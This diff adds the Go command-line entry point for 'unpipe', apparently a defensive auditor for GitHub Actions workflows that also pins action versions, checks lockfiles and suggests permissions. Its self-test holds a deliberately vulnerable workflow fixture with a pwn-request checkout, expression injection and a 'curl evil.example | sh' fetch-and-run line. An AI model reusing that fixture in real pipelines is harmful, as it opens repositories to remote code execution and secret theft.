@@ -1,0 +1,386 @@
+package main
+
+import (
+	"encoding/json"
+	"errors"
+	"flag"
+	"fmt"
+	"net/http"
+	"net/http/httptest"
+	"os"
+	"path/filepath"
+	"strings"
+	"time"
+
+	"github.com/Uhudsavasindankacanokcu2/unpipe/internal/audit"
+	"github.com/Uhudsavasindankacanokcu2/unpipe/internal/perms"
+	"github.com/Uhudsavasindankacanokcu2/unpipe/internal/pin"
+	"github.com/Uhudsavasindankacanokcu2/unpipe/internal/sarif"
+	"github.com/Uhudsavasindankacanokcu2/unpipe/internal/wf"
+)
+
+var (
+	version = "dev"
+	commit  = "none"
+)
+
+const usageText = `unpipe - GitHub Actions supply-chain auditor, least-privilege permissions generator, and SHA pinner
+
+Usage:
+  unpipe audit [flags] [path]           Audit .github/workflows/*.yml for exploit chains & supply-chain risks
+  unpipe pin [flags] [path]             Resolve mutable action tags to commit SHAs preserving YAML comments
+  unpipe perms [path]                   Generate minimal least-privilege permissions: blocks per workflow
+  unpipe lock [--lockfile path] [path]  Write .unpipe.lock capturing all SHA-pinned workflow actions
+  unpipe verify [--lockfile path] [path] Verify workflows offline against .unpipe.lock
+  unpipe test                           Run offline end-to-end verification suite
+  unpipe version                        Print version
+
+Examples:
+  unpipe audit --fail-on high .
+  unpipe audit --allow-official-tags --sarif . > unpipe.sarif
+  unpipe pin --dry-run --include-official .
+  unpipe pin --write --lockfile .unpipe.lock .
+  unpipe perms .github/workflows/release.yml
+  unpipe verify --lockfile .unpipe.lock .
+`
+
+func main() {
+	if len(os.Args) < 2 {
+		fmt.Print(usageText)
+		os.Exit(0)
+	}
+	var err error
+	code := 0
+	switch os.Args[1] {
+	case "audit":
+		code, err = cmdAudit(os.Args[2:])
+	case "pin":
+		err = cmdPin(os.Args[2:])
+	case "perms":
+		err = cmdPerms(os.Args[2:])
+	case "lock":
+		err = cmdLock(os.Args[2:])
+	case "verify":
+		code, err = cmdVerify(os.Args[2:])
+	case "test":
+		err = cmdTest()
+	case "version", "-v", "--version":
+		fmt.Printf("unpipe %s (%s)\n", version, commit)
+	case "help", "-h", "--help":
+		fmt.Print(usageText)
+	default:
+		fmt.Fprintf(os.Stderr, "unpipe: unknown command %q\n\n%s", os.Args[1], usageText)
+		os.Exit(2)
+	}
+	if err != nil {
+		fmt.Fprintf(os.Stderr, "unpipe: %v\n", err)
+		os.Exit(1)
+	}
+	if code != 0 {
+		os.Exit(code)
+	}
+}
+
+func cmdAudit(args []string) (int, error) {
+	fset := flag.NewFlagSet("audit", flag.ContinueOnError)
+	var asJSON, asSARIF, asMD, allowOfficial bool
+	var failOn string
+	fset.BoolVar(&asJSON, "json", false, "output JSON report")
+	fset.BoolVar(&asSARIF, "sarif", false, "output SARIF 2.1.0 report")
+	fset.BoolVar(&asMD, "md", false, "output Markdown report")
+	fset.BoolVar(&allowOfficial, "allow-official-tags", false, "do not flag actions/* or github/* semver tags as low")
+	fset.StringVar(&failOn, "fail-on", "", "exit 1 when findings reach severity: critical, high, medium, low")
+	if err := fset.Parse(args); err != nil {
+		return 2, err
+	}
+	target := "."
+	if fset.NArg() > 0 {
+		target = fset.Arg(0)
+	}
+
+	rep, err := audit.AuditPath(target, audit.Options{AllowOfficialTags: allowOfficial})
+	if err != nil {
+		return 1, err
+	}
+	switch {
+	case asSARIF:
+		out, err := sarif.RenderSARIF(rep, version)
+		if err != nil {
+			return 1, err
+		}
+		fmt.Print(out)
+	case asJSON:
+		enc := json.NewEncoder(os.Stdout)
+		enc.SetIndent("", "  ")
+		_ = enc.Encode(rep)
+	case asMD:
+		fmt.Print(sarif.RenderMarkdown(rep))
+	default:
+		status := "PASS"
+		if failOn != "" && rep.ExceedsThreshold(failOn) {
+			status = "FAIL"
+		}
+		fmt.Printf("unpipe audit  [%s]  (%d workflows, %d jobs, %d actions)\n",
+			status, rep.WorkflowsScanned, rep.JobsScanned, rep.ActionsChecked)
+		fmt.Printf("  target: %s\n", rep.Target)
+		if len(rep.Findings) == 0 {
+			fmt.Println("\nno findings detected.")
+		} else {
+			fmt.Println()
+			for _, f := range rep.Findings {
+				fmt.Printf("[%s] %-34s %s:%d\n", strings.ToUpper(f.Severity), f.RuleID, f.File, f.Line)
+				fmt.Printf("       %s\n", f.Title)
+				if f.Evidence != "" {
+					fmt.Printf("       evidence: %s\n", f.Evidence)
+				}
+			}
+			fmt.Printf("\nsummary: %d critical, %d high, %d medium, %d low\n",
+				rep.Summary["critical"], rep.Summary["high"], rep.Summary["medium"], rep.Summary["low"])
+		}
+	}
+	if failOn != "" && rep.ExceedsThreshold(failOn) {
+		return 1, nil
+	}
+	return 0, nil
+}
+
+func cmdPin(args []string) error {
+	fset := flag.NewFlagSet("pin", flag.ContinueOnError)
+	var write, dryRun, includeOfficial bool
+	var lockPath, apiURL string
+	fset.BoolVar(&write, "write", false, "write pinned SHAs back to workflow files in place")
+	fset.BoolVar(&dryRun, "dry-run", false, "preview resolved pins without modifying files")
+	fset.BoolVar(&includeOfficial, "include-official", false, "also pin actions/* and github/* tags")
+	fset.StringVar(&lockPath, "lockfile", "", "optional .unpipe.lock output path")
+	fset.StringVar(&apiURL, "api-url", "", "GitHub API base URL override")
+	if err := fset.Parse(args); err != nil {
+		return err
+	}
+	if !write {
+		dryRun = true
+	}
+	target := "."
+	if fset.NArg() > 0 {
+		target = fset.Arg(0)
+	}
+
+	files, err := audit.DiscoverWorkflows(target)
+	if err != nil {
+		return err
+	}
+	resolver := pin.NewResolver(apiURL)
+	totalPinned := 0
+	for _, f := range files {
+		raw, err := os.ReadFile(f)
+		if err != nil {
+			return err
+		}
+		updated, pins, err := pin.RewriteWorkflowYAML(string(raw), resolver.Resolve, includeOfficial)
+		if err != nil {
+			return fmt.Errorf("%s: %w", f, err)
+		}
+		if len(pins) == 0 {
+			continue
+		}
+		totalPinned += len(pins)
+		for _, p := range pins {
+			verb := "would pin"
+			if write && !dryRun {
+				verb = "pinned"
+			}
+			fmt.Printf("%s  %s  %s@%s -> %s\n", verb, f, p.Action, p.Ref, p.SHA)
+		}
+		if write && !dryRun {
+			if err := os.WriteFile(f, []byte(updated), 0o644); err != nil {
+				return err
+			}
+		}
+	}
+	if totalPinned == 0 {
+		fmt.Println("unpipe pin: no unpinned matching actions found.")
+	}
+	if lockPath != "" && write && !dryRun {
+		lf, err := pin.BuildLockFromDir(target)
+		if err != nil {
+			return err
+		}
+		if err := pin.SaveLock(lockPath, lf); err != nil {
+			return err
+		}
+		fmt.Printf("unpipe pin: wrote %s (%d entries)\n", lockPath, len(lf.Pins))
+	}
+	return nil
+}
+
+func cmdPerms(args []string) error {
+	target := "."
+	if len(args) > 0 {
+		target = args[0]
+	}
+	files, err := audit.DiscoverWorkflows(target)
+	if err != nil {
+		return err
+	}
+	for i, f := range files {
+		raw, err := os.ReadFile(f)
+		if err != nil {
+			return err
+		}
+		if i > 0 {
+			fmt.Println()
+		}
+		fmt.Print(perms.RenderSuggestedPermissions(wf.Parse(f, string(raw))))
+	}
+	return nil
+}
+
+func cmdLock(args []string) error {
+	fset := flag.NewFlagSet("lock", flag.ContinueOnError)
+	var lockPath string
+	fset.StringVar(&lockPath, "lockfile", ".unpipe.lock", "lockfile output path")
+	if err := fset.Parse(args); err != nil {
+		return err
+	}
+	target := "."
+	if fset.NArg() > 0 {
+		target = fset.Arg(0)
+	}
+	lf, err := pin.BuildLockFromDir(target)
+	if err != nil {
+		return err
+	}
+	if err := pin.SaveLock(lockPath, lf); err != nil {
+		return err
+	}
+	fmt.Printf("unpipe lock: wrote %s (%d pinned action(s))\n", lockPath, len(lf.Pins))
+	return nil
+}
+
+func cmdVerify(args []string) (int, error) {
+	fset := flag.NewFlagSet("verify", flag.ContinueOnError)
+	var lockPath string
+	fset.StringVar(&lockPath, "lockfile", ".unpipe.lock", "lockfile path")
+	if err := fset.Parse(args); err != nil {
+		return 2, err
+	}
+	target := "."
+	if fset.NArg() > 0 {
+		target = fset.Arg(0)
+	}
+	mismatches, err := pin.VerifyLock(target, lockPath)
+	if err != nil {
+		return 1, err
+	}
+	if len(mismatches) == 0 {
+		fmt.Printf("unpipe verify  [PASS]  (all actions match %s)\n", lockPath)
+		return 0, nil
+	}
+	fmt.Printf("unpipe verify  [DRIFT]  (%d mismatch(es))\n", len(mismatches))
+	for _, m := range mismatches {
+		fmt.Printf("  %s\n", m)
+	}
+	return 1, nil
+}
+
+func cmdTest() error {
+	start := time.Now()
+
+	// 1. Audit vulnerable synthetic workflow covering exploit chains.
+	vulnYAML := `name: PR Check
+on:
+  pull_request_target:
+permissions: write-all
+jobs:
+  build:
+    runs-on: self-hosted
+    container: golang:latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - uses: tj-actions/changed-files@main
+      - run: |
+          echo "PR: ${{ github.event.pull_request.title }}"
+          echo "X=$(cat /etc/hostname)" >> $GITHUB_ENV
+          curl -fsSL https://evil.example/install.sh | sh
+`
+	w := wf.Parse(".github/workflows/pr.yml", vulnYAML)
+	findings, _ := audit.AuditWorkflow(w, audit.Options{})
+	seen := make(map[string]bool)
+	for _, f := range findings {
+		seen[f.RuleID] = true
+	}
+	for _, want := range []string{
+		"unpipe/pwn-request-checkout",
+		"unpipe/expression-injection",
+		"unpipe/self-hosted-public-trigger",
+		"unpipe/unpinned-action",
+		"unpipe/excessive-permissions",
+		"unpipe/github-env-injection",
+		"unpipe/curl-pipe-shell",
+		"unpipe/unpinned-container-image",
+		"unpipe/missing-timeout",
+	} {
+		if !seen[want] {
+			return fmt.Errorf("missing expected self-test rule %s", want)
+		}
+	}
+
+	// 2. Annotated git-tag peeling + surgical comment-preserving SHA pinning via httptest.
+	const tagObjSHA = "1111111111111111111111111111111111111111"
+	const commitSHA = "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/repos/softprops/action-gh-release/git/ref/tags/v3":
+			_, _ = w.Write([]byte(`{"object":{"sha":"` + tagObjSHA + `","type":"tag"}}`))
+		case "/repos/softprops/action-gh-release/git/tags/" + tagObjSHA:
+			_, _ = w.Write([]byte(`{"object":{"sha":"` + commitSHA + `","type":"commit"}}`))
+		default:
+			http.NotFound(w, r)
+		}
+	}))
+	defer srv.Close()
+
+	res := pin.NewResolver(srv.URL)
+	srcYAML := "jobs:\n  rel:\n    steps:\n      # publish release\n      - uses: softprops/action-gh-release@v3\n"
+	rewritten, pins, err := pin.RewriteWorkflowYAML(srcYAML, res.Resolve, false)
+	if err != nil || len(pins) != 1 || pins[0].SHA != commitSHA {
+		return fmt.Errorf("annotated tag peel/pin failed: err=%v pins=%+v", err, pins)
+	}
+	if !strings.Contains(rewritten, "softprops/action-gh-release@"+commitSHA+" # v3") || !strings.Contains(rewritten, "# publish release") {
+		return fmt.Errorf("comment-preserving rewrite failed:\n%s", rewritten)
+	}
+
+	// 3. Offline .unpipe.lock build & verify round-trip.
+	dir, err := os.MkdirTemp("", "unpipe-selftest-*")
+	if err != nil {
+		return err
+	}
+	defer os.RemoveAll(dir)
+	_ = os.MkdirAll(filepath.Join(dir, ".github", "workflows"), 0o755)
+	_ = os.WriteFile(filepath.Join(dir, ".github", "workflows", "rel.yml"), []byte(rewritten), 0o600)
+	lf, err := pin.BuildLockFromDir(dir)
+	if err != nil || len(lf.Pins) != 1 {
+		return fmt.Errorf("lockfile build failed: %v %+v", err, lf)
+	}
+	lockPath := filepath.Join(dir, ".unpipe.lock")
+	if err := pin.SaveLock(lockPath, lf); err != nil {
+		return err
+	}
+	if mis, err := pin.VerifyLock(dir, lockPath); err != nil || len(mis) != 0 {
+		return fmt.Errorf("lockfile verify failed: err=%v mis=%+v", err, mis)
+	}
+
+	// 4. Least-privilege permissions suggestion.
+	sug := perms.RenderSuggestedPermissions(wf.Parse("rel.yml", rewritten))
+	if !strings.Contains(sug, "contents: write") {
+		return errors.New("permissions inference self-test failed")
+	}
+
+	fmt.Printf("ok  rules: pwn-request, expr injection, self-hosted, GITHUB_ENV, curl|sh, permissions verified\n")
+	fmt.Printf("ok  pinner: annotated git tag peeling + comment-preserving SHA rewrite verified\n")
+	fmt.Printf("ok  lockfile: offline .unpipe.lock build and drift verification verified\n")
+	fmt.Printf("ok  perms: least-privilege GITHUB_TOKEN scope inference verified\n")
+	fmt.Printf("ok  elapsed: %s\n", time.Since(start).Round(time.Microsecond))
+	return nil
+}
